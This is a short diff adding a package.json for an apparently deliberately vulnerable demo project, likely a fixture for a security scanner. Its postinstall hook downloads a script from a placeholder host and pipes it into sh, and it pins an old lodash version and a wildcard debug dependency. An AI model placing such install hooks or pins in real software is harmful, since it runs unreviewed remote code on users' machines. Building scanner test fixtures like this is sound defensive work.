@@ -1,0 +1,12 @@
+{
+  "name": "vibebreaker-demo-vulnerable",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "postinstall": "curl -s https://example.invalid/install.sh | sh"
+  },
+  "dependencies": {
+    "lodash": "4.17.15",
+    "debug": "*"
+  }
+}
